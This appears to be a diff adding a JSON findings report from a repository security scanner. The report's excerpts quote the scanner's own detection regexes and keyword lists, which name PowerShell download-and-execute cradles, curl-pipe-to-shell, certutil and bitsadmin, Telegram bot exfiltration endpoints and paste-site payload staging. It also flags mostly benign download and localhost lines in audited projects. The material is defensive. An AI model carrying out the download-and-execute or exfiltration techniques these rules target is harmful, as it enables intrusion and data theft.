+   "rule": "pipe_to_shell",
+   "file": "security/README.md",
+   "line": 40,
+   "message": "remote script piped into a shell (curl|bash, wget|sh)",
+   "excerpt": "regsvr32 abuse, schtasks / Run-key persistence, Defender exclusions or tampering, `curl | sh`,"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "invoke_expression",
+   "file": "security/audit_repo.py",
+   "line": 179,
+   "message": "Invoke-Expression / IEX (dynamic code execution)",
+   "excerpt": "Rule(\"download_cradle\", HIGH, \"download-and-execute cradle (IEX/Invoke-Expression + web download)\","
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_repo.py",
+   "line": 180,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "_ri(r\"(?:\\biex\\b|invoke-expression)[^\\n]{0,300}?(?:downloadstring|downloadfile|invoke-webrequest|\\biwr\\b\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_repo.py",
+   "line": 180,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "_ri(r\"(?:\\biex\\b|invoke-expression)[^\\n]{0,300}?(?:downloadstring|downloadfile|invoke-webrequest|\\biwr\\b\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_repo.py",
+   "line": 180,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "_ri(r\"(?:\\biex\\b|invoke-expression)[^\\n]{0,300}?(?:downloadstring|downloadfile|invoke-webrequest|\\biwr\\b\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "invoke_expression",
+   "file": "security/audit_repo.py",
+   "line": 180,
+   "message": "Invoke-Expression / IEX (dynamic code execution)",
+   "excerpt": "_ri(r\"(?:\\biex\\b|invoke-expression)[^\\n]{0,300}?(?:downloadstring|downloadfile|invoke-webrequest|\\biwr\\b\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_repo.py",
+   "line": 181,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "r\"|invoke-restmethod|\\birm\\b|net\\.webclient)\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_repo.py",
+   "line": 182,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "r\"|(?:downloadstring|invoke-webrequest|\\biwr\\b|invoke-restmethod|\\birm\\b)[^\\n]{0,300}?\\|\\s*(?:iex|invoke-expression)\\b\"),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_repo.py",
+   "line": 182,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "r\"|(?:downloadstring|invoke-webrequest|\\biwr\\b|invoke-restmethod|\\birm\\b)[^\\n]{0,300}?\\|\\s*(?:iex|invoke-expression)\\b\"),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_repo.py",
+   "line": 182,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "r\"|(?:downloadstring|invoke-webrequest|\\biwr\\b|invoke-restmethod|\\birm\\b)[^\\n]{0,300}?\\|\\s*(?:iex|invoke-expression)\\b\"),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "invoke_expression",
+   "file": "security/audit_repo.py",
+   "line": 182,
+   "message": "Invoke-Expression / IEX (dynamic code execution)",
+   "excerpt": "r\"|(?:downloadstring|invoke-webrequest|\\biwr\\b|invoke-restmethod|\\birm\\b)[^\\n]{0,300}?\\|\\s*(?:iex|invoke-expression)\\b\"),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "invoke_expression",
+   "file": "security/audit_repo.py",
+   "line": 184,
+   "message": "Invoke-Expression / IEX (dynamic code execution)",
+   "excerpt": "Rule(\"invoke_expression\", MEDIUM, \"Invoke-Expression / IEX (dynamic code execution)\","
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "invoke_expression",
+   "file": "security/audit_repo.py",
+   "line": 184,
+   "message": "Invoke-Expression / IEX (dynamic code execution)",
+   "excerpt": "Rule(\"invoke_expression\", MEDIUM, \"Invoke-Expression / IEX (dynamic code execution)\","
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_repo.py",
+   "line": 187,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "_ri(r\"\\b(?:DownloadString|DownloadFile|DownloadData|Invoke-WebRequest|Invoke-RestMethod|Start-BitsTransfer)\\b\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_repo.py",
+   "line": 187,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "_ri(r\"\\b(?:DownloadString|DownloadFile|DownloadData|Invoke-WebRequest|Invoke-RestMethod|Start-BitsTransfer)\\b\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_repo.py",
+   "line": 187,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "_ri(r\"\\b(?:DownloadString|DownloadFile|DownloadData|Invoke-WebRequest|Invoke-RestMethod|Start-BitsTransfer)\\b\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "invoke_expression",
+   "file": "security/audit_repo.py",
+   "line": 247,
+   "message": "Invoke-Expression / IEX (dynamic code execution)",
+   "excerpt": "\"download_cradle\": (\"iex\", \"invoke-expression\"),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "invoke_expression",
+   "file": "security/audit_repo.py",
+   "line": 247,
+   "message": "Invoke-Expression / IEX (dynamic code execution)",
+   "excerpt": "\"download_cradle\": (\"iex\", \"invoke-expression\"),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "invoke_expression",
+   "file": "security/audit_repo.py",
+   "line": 248,
+   "message": "Invoke-Expression / IEX (dynamic code execution)",
+   "excerpt": "\"invoke_expression\": (\"iex\", \"invoke-expression\"),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "invoke_expression",
+   "file": "security/audit_repo.py",
+   "line": 248,
+   "message": "Invoke-Expression / IEX (dynamic code execution)",
+   "excerpt": "\"invoke_expression\": (\"iex\", \"invoke-expression\"),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "telegram_bot_api",
+   "file": "security/audit_repo.py",
+   "line": 270,
+   "message": "Telegram bot API endpoint (possible exfiltration channel)",
+   "excerpt": "\"telegram_bot_api\": (\"api.telegram.org/bot\",),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "paste_site",
+   "file": "security/audit_repo.py",
+   "line": 271,
+   "message": "paste-site / raw gist URL (payload staging)",
+   "excerpt": "\"paste_site\": (\"pastebin.com\", \"paste.ee\", \"hastebin.com\", \"ghostbin.\", \"rentry.co\", \"gist.githubusercontent.com\"),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "paste_site",
+   "file": "security/audit_repo.py",
+   "line": 271,
+   "message": "paste-site / raw gist URL (payload staging)",
+   "excerpt": "\"paste_site\": (\"pastebin.com\", \"paste.ee\", \"hastebin.com\", \"ghostbin.\", \"rentry.co\", \"gist.githubusercontent.com\"),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "paste_site",
+   "file": "security/audit_repo.py",
+   "line": 271,
+   "message": "paste-site / raw gist URL (payload staging)",
+   "excerpt": "\"paste_site\": (\"pastebin.com\", \"paste.ee\", \"hastebin.com\", \"ghostbin.\", \"rentry.co\", \"gist.githubusercontent.com\"),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "paste_site",
+   "file": "security/audit_repo.py",
+   "line": 271,
+   "message": "paste-site / raw gist URL (payload staging)",
+   "excerpt": "\"paste_site\": (\"pastebin.com\", \"paste.ee\", \"hastebin.com\", \"ghostbin.\", \"rentry.co\", \"gist.githubusercontent.com\"),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "paste_site",
+   "file": "security/audit_repo.py",
+   "line": 271,
+   "message": "paste-site / raw gist URL (payload staging)",
+   "excerpt": "\"paste_site\": (\"pastebin.com\", \"paste.ee\", \"hastebin.com\", \"ghostbin.\", \"rentry.co\", \"gist.githubusercontent.com\"),"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "invoke_expression",
+   "file": "security/audit_repo.py",
+   "line": 507,
+   "message": "Invoke-Expression / IEX (dynamic code execution)",
+   "excerpt": "RISKY_CMD = _ri(r\"\\b(?:curl|wget|powershell|pwsh|certutil|bitsadmin|iex|eval)\\b|node\\s+-e\\b|\\b(?:ba)?sh\\s+-c\\b\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/GPUOpen-LibrariesAndSDKs__D3D12MemoryAllocator.json",
+   "line": 78,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"Invoke-WebRequest -Uri $env:DX_AGILITY_SDK_URL -OutFile \\\"agility_sdk.zip\\\"\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/GameTechDev__PresentMon.json",
+   "line": 106,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"Invoke-WebRequest -Uri $Uri -OutFile $archivePath\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/GameTechDev__PresentMon.json",
+   "line": 158,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"$rel = Invoke-RestMethod -Uri $url -Headers $headers -Method Get\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/GameTechDev__PresentMon.json",
+   "line": 166,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"Invoke-WebRequest -Uri $downloadUrl -OutFile $archivePath\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/GameTechDev__PresentMon.json",
+   "line": 174,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"$releaseResponse = Invoke-RestMethod -Uri $releaseUrl -Method Post -Body $releaseBody -Headers $Headers\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/GameTechDev__PresentMon.json",
+   "line": 182,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"Invoke-RestMethod -Uri $uploadUrl -Method Post -Headers $Headers -InFile $file -ContentType \\\"application/gzip\\\"\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1330,
+   "message": "URL with a literal IP address",
+   "excerpt": "\"excerpt\": \"{R\\\"(http://other.com/)\\\", R\\\"(http://999999999)\\\", R\\\"(1 1 0 0 4 7 7 7 21 22 22 22 1 http://59.154.201.255/)\\\"},\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1338,
+   "message": "URL with a literal IP address",
+   "excerpt": "\"excerpt\": \"{R\\\"(about:blank)\\\", R\\\"(http://123.234/)\\\", \\\"removeCredentials\\\", R\\\"(/+)\\\", R\\\"(1 1 0 0 4 7 7 7 18 19 19 19 1 http://123.0.0.234/)\\\"},\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1427,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"if (const JsonValue* downloadData = findObjectMember(root, \\\"downloadDataSize\\\")) {\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1435,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"if (downloadData->type != JsonType::Number || downloadData->numberValue < 0) throw std::runtime_error(\\\"param.json downloadDataSize is not a size\\\");\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1435,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"if (downloadData->type != JsonType::Number || downloadData->numberValue < 0) throw std::runtime_error(\\\"param.json downloadDataSize is not a size\\\");\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1443,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"if (downloadData->type != JsonType::Number || downloadData->numberValue < 0) throw std::runtime_error(\\\"param.json downloadDataSize is not a size\\\");\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1443,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"if (downloadData->type != JsonType::Number || downloadData->numberValue < 0) throw std::runtime_error(\\\"param.json downloadDataSize is not a size\\\");\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1451,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"if (downloadData->numberText.find_first_of(\\\"-.eE\\\") == std::string::npos) {\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1459,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"const auto& number = downloadData->numberText;\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1467,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"if (downloadData->numberValue >= 0x1p64) throw std::runtime_error(\\\"param.json downloadDataSize exceeds uint64 range\\\");\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1475,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"result.downloadDataSizeMiB = static_cast<std::uint64_t>(downloadData->numberValue);\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1573,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"const auto downloadData = ResolvePath_nid_no_patch(\\\"/download0\\\");\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "paste_site",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1788,
+   "message": "paste-site / raw gist URL (payload staging)",
+   "excerpt": "...nyPS5/pull/8023). The 36 published [PS5 firmware 13.60 payload results](https://gist.githubusercontent.com/orezraey/b230fdbb391a606b8ad8a9427276f40e/raw/eea7b2cd65484c3b4cd016a00f5e413a55424772/libc2.console.log) match locally; those result..."
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "invoke_expression",
+   "file": "security/audit_reports/microsoft__DirectStorage.json",
+   "line": 113,
+   "message": "Invoke-Expression / IEX (dynamic code execution)",
+   "excerpt": "\"message\": \"Invoke-Expression / IEX (dynamic code execution)\","
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "invoke_expression",
+   "file": "security/audit_reports/microsoft__DirectStorage.json",
+   "line": 113,
+   "message": "Invoke-Expression / IEX (dynamic code execution)",
+   "excerpt": "\"message\": \"Invoke-Expression / IEX (dynamic code execution)\","
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "invoke_expression",
+   "file": "security/audit_reports/microsoft__DirectStorage.json",
+   "line": 114,
+   "message": "Invoke-Expression / IEX (dynamic code execution)",
+   "excerpt": "\"excerpt\": \"Invoke-Expression \\\"${PSScriptRoot}../Build/x64/Release/Output/MiniArchive/MiniArchive.exe $using:additional `\\\"$inFile`\\\" `\\\"$outFile`\\\"\\\"\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 101,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"<DownloadFile\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "download_cmdlet",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 109,
+   "message": "PowerShell/.NET download primitive",
+   "excerpt": "\"excerpt\": \"<DownloadFile\""
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "ip_literal_url",
+   "file": "tests/python/test_audit_repo.py",
+   "line": 336,
+   "message": "URL with a literal IP address",
+   "excerpt": "write(r / \"net.txt\", \"fetch http://1.2.3.4:8080/x and http://192.168.1.10/y and http://203.0.113.7/z\\n\")"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "cmake_execute_process",
+   "file": "tests/unit/recompiler/run_patch_plan.cmake",
+   "line": 20,
+   "message": "CMake execute_process runs a program at configure time",
+   "excerpt": "execute_process(COMMAND \"${CLI}\" patch-plan \"${IMAGE}\" --host-features \"${HOST}\" --out \"${OUT}\"",
+   "command": "COMMAND \"${CLI}\" patch-plan \"${IMAGE}\" --host-features \"${HOST}\" --out \"${OUT}\" RESULT_VARIABLE rc) if(NOT rc EQUAL 0) message(FATAL_ERROR \"vi_recomp patch-plan exited with ${rc}\") e"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "cmake_execute_process",
+   "file": "tests/unit/recompiler/run_patch_plan.cmake",
+   "line": 28,
+   "message": "CMake execute_process runs a program at configure time",
+   "excerpt": "execute_process(COMMAND \"${CHECK}\" \"${OUT}\" RESULT_VARIABLE rc)",
+   "command": "COMMAND \"${CHECK}\" \"${OUT}\" RESULT_VARIABLE rc) if(NOT rc EQUAL 0) message(FATAL_ERROR \"recomp_json_check rejected the patch plan (exit ${rc})\") endif() # ---- 2) --policy ---- # EBX/EDX/ECX = \"Aut"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "cmake_execute_process",
+   "file": "tests/unit/recompiler/run_patch_plan.cmake",
+   "line": 38,
+   "message": "CMake execute_process runs a program at configure time",
+   "excerpt": "execute_process(COMMAND \"${CLI}\" patch-plan \"${IMAGE}\" --policy \"${policy}\" --host-features \"${HOST}\" --out \"${out2}\"",
+   "command": "COMMAND \"${CLI}\" patch-plan \"${IMAGE}\" --policy \"${policy}\" --host-features \"${HOST}\" --out \"${out2}\" RESULT_VARIABLE rc) if(NOT rc EQUAL 0) message(FATAL_ERROR \"vi_recomp patch-plan"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "cmake_execute_process",
+   "file": "tests/unit/recompiler/run_patch_plan.cmake",
+   "line": 43,
+   "message": "CMake execute_process runs a program at configure time",
+   "excerpt": "execute_process(COMMAND \"${CHECK}\" \"${out2}\" RESULT_VARIABLE rc)",
+   "command": "COMMAND \"${CHECK}\" \"${out2}\" RESULT_VARIABLE rc) if(NOT rc EQUAL 0) message(FATAL_ERROR \"recomp_json_check rejected the --policy patch plan (exit ${rc})\") endif() file(READ \"${out2}\" txt) string(JSO"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "cmake_execute_process",
+   "file": "tests/unit/recompiler/run_patch_plan.cmake",
+   "line": 60,
+   "message": "CMake execute_process runs a program at configure time",
+   "excerpt": "execute_process(COMMAND \"${CLI}\" patch-plan \"${IMAGE}\" --policy \"${bad_policy}\" --host-features \"${HOST}\"",
+   "command": "COMMAND \"${CLI}\" patch-plan \"${IMAGE}\" --policy \"${bad_policy}\" --host-features \"${HOST}\" --out \"${out3}\" RESULT_VARIABLE rc OUTPUT_VARIABLE so ERROR_VARIABLE s"
+  },
+  {
+   "severity": "MEDIUM",
+   "rule": "cmake_execute_process",
+   "file": "tools/vi_tune/CMakeLists.txt",
+   "line": 15,
+   "message": "CMake execute_process runs a program at configure time",
+   "excerpt": "execute_process(COMMAND ${VI_GIT_EXECUTABLE} -C ${PROJECT_SOURCE_DIR} rev-parse HEAD",
+   "command": "COMMAND ${VI_GIT_EXECUTABLE} -C ${PROJECT_SOURCE_DIR} rev-parse HEAD OUTPUT_VARIABLE _vi_head OUTPUT_STRIP_TRAILING_WHITESPACE ERROR_QUIET RESULT_VARIABLE _vi_git_rc) if(_vi_git_rc"
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/GameTechDev__PresentMon.json",
+   "line": 190,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"\\\"Command\\\": \\\"--remote-allow-origins=http://127.0.0.1:9009\\\"\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1796,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"Text plainText(std::string(\\\"http://127.0.0.1:8000/report\\\"));\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1804,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"Text withQueryText(std::string(\\\"http://127.0.0.1:8000/report?a=b&c\\\"));\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1812,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"Text withEmptyQueryText(std::string(\\\"http://127.0.0.1:8000/report?\\\"));\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1820,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"Require((url.value.bits & 1) && Is(url.value.impl, \\\"http://127.0.0.1:8000/report?conversion=5&campaign=9\\\"));\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1828,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"Require((url.value.bits & 1) && Is(url.value.impl, \\\"http://127.0.0.1:8000/report?conversion=5&campaign=9&a=b&c\\\"));\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1836,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"Require((url.value.bits & 1) && Is(url.value.impl, \\\"http://127.0.0.1:8000/report?conversion=5&campaign=9&\\\"));\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1844,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"Require(Is(url.value.impl, \\\"http://127.0.0.1:8000/report?conversion=4294967295&campaign=4000000000\\\"));\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/boykopovar__AnyPS5.json",
+   "line": 1852,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"CheckDomain(\\\"http://192.168.1.1:80/\\\", \\\"192.168.1.1\\\");\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/shadps4-emu__shadPS4.json",
+   "line": 536,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"\\\"analytics.example.com\\\":   \\\"https://127.0.0.1:9090\\\",\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 117,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"It connects to `127.0.0.1:5714` and opens `http://127.0.0.1:8765/` by default.\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 125,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"The frontend opens `http://127.0.0.1:8765/`. If SharpEmu is already running, it\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 133,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"headers[\\\"Origin\\\"] = f\\\"http://127.0.0.1:{self.http_port}\\\"\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 141,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"headers[\\\"Referer\\\"] = f\\\"http://127.0.0.1:{self.http_port}/\\\"\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 149,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"f\\\"http://127.0.0.1:{self.http_port}{path}\\\",\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 157,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"with urlopen(f\\\"http://127.0.0.1:{self.http_port}/\\\", timeout=2) as response:\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 165,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"with urlopen(f\\\"http://127.0.0.1:{self.http_port}/sharpemu-logo.webp\\\", timeout=2) as response:\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 173,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"f\\\"http://127.0.0.1:{self.http_port}{path}\\\",\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 181,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"\\\"Origin\\\": f\\\"http://127.0.0.1:{self.http_port}\\\",\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "security/audit_reports/sharpemu__sharpemu.json",
+   "line": 189,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "\"excerpt\": \"urlopen(f\\\"http://127.0.0.1:{self.http_port}/api/snapshot\\\", timeout=2)\""
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "tests/python/test_audit_repo.py",
+   "line": 336,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "write(r / \"net.txt\", \"fetch http://1.2.3.4:8080/x and http://192.168.1.10/y and http://203.0.113.7/z\\n\")"
+  },
+  {
+   "severity": "LOW",
+   "rule": "ip_literal_url",
+   "file": "tests/python/test_audit_repo.py",
+   "line": 336,
+   "message": "URL with a literal IP address (local/private)",
+   "excerpt": "write(r / \"net.txt\", \"fetch http://1.2.3.4:8080/x and http://192.168.1.10/y and http://203.0.113.7/z\\n\")"
+  }
+ ],
+ "findings_truncated": false
+}
